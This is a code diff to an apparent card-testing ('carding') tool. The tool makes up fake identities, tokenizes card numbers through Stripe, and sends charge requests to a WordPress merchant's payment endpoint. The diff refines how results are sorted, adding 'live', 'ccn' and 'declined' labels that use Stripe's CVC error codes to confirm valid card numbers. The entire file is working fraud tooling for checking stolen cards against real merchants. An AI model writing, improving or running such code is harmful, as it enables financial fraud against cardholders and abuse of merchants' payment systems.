@@ -30,16 +30,42 @@ def _identity() -> dict[str, str]:
     return {"name": f"{first}+{last}", "email": f"{first}.{last}@gmail.com"}
 
 
-def _classify(text: str) -> str:
+_CCN_ERROR_CODES = frozenset({"incorrect_cvc", "invalid_cvc"})
+
+_CCN_TEXT_FRAGMENTS = (
+    "security code",
+    "incorrect_cvc",
+    "invalid_cvc",
+    "incorrect cvc",
+    "cvc_check",
+    "verification code",
+)
+
+
+def _charge_text_implies_ccn(text: str) -> bool:
     lowered = text.lower()
-    if "security code is" in lowered or "security code" in lowered:
-        return "ccn"
+    return any(fragment in lowered for fragment in _CCN_TEXT_FRAGMENTS)
+
+
+def resolve_outcome(
+    charge_text: str,
+    *,
+    cvc_check: str | None = None,
+    token_error_code: str | None = None,
+) -> str:
+    lowered = charge_text.lower()
     if "true" in lowered or "payment successful" in lowered:
         return "live"
-    if "declined" in lowered:
-        return "declined"
     if "purchase" in lowered or "funds" in lowered:
         return "valid"
+    if token_error_code in _CCN_ERROR_CODES:
+        return "ccn"
+    if cvc_check == "fail":
+        return "ccn"
+    if _charge_text_implies_ccn(charge_text):
+        return "ccn"
+    if "declined" in lowered:
+        return "declined"
     return "declined"
 
 
@@ -103,12 +129,29 @@ async def check_card(number: str, month: str, year: str, cvc: str, amount: int =
     if not isinstance(token_body, dict):
         raise ValueError(f"Stripe token: {token_res.text[:300]}")
     if "id" not in token_body:
-        raise ValueError(f"Stripe token: {_stripe_api_error(token_body, token_res.text[:300])}")
+        err = token_body.get("error")
+        code = err.get("code") if isinstance(err, dict) else None
+        message = _stripe_api_error(token_body, token_res.text[:300])
+        if code in _CCN_ERROR_CODES:
+            card = err.get("card") if isinstance(err, dict) else None
+            if not isinstance(card, dict):
+                card = {}
+            return {
+                "outcome": "ccn",
+                "message": message,
+                "brand": card.get("brand"),
+                "country": card.get("country"),
+                "elapsed": round(time.perf_counter() - started, 2),
+            }
+        raise ValueError(f"Stripe token: {message}")
 
     token_id = token_body["id"]
     card = token_body.get("card") or {}
     if not isinstance(card, dict):
         card = {}
+    cvc_check = card.get("cvc_check")
+    if not isinstance(cvc_check, str):
+        cvc_check = None
 
     charge_payload = {
         "action": "wp_full_stripe_payment_charge",
@@ -128,6 +171,7 @@ async def check_card(number: str, month: str, year: str, cvc: str, amount: int =
         },
         cookies={"stripe_mid": muid, "stripe_sid": sid},
     )
+    charge_json = None
     try:
         charge_json = charge_res.json()
         if isinstance(charge_json, dict):
@@ -142,8 +186,12 @@ async def check_card(number: str, month: str, year: str, cvc: str, amount: int =
     if charge_res.status_code >= 400:
         message = f"HTTP {charge_res.status_code}: {message}"[:500]
 
+    classify_text = charge_res.text
+    if isinstance(charge_json, dict):
+        classify_text = f"{classify_text}\n{charge_json}"
+
     return {
-        "outcome": _classify(charge_res.text),
+        "outcome": resolve_outcome(classify_text, cvc_check=cvc_check),
         "message": message,
         "brand": card.get("brand"),
         "country": card.get("country"),
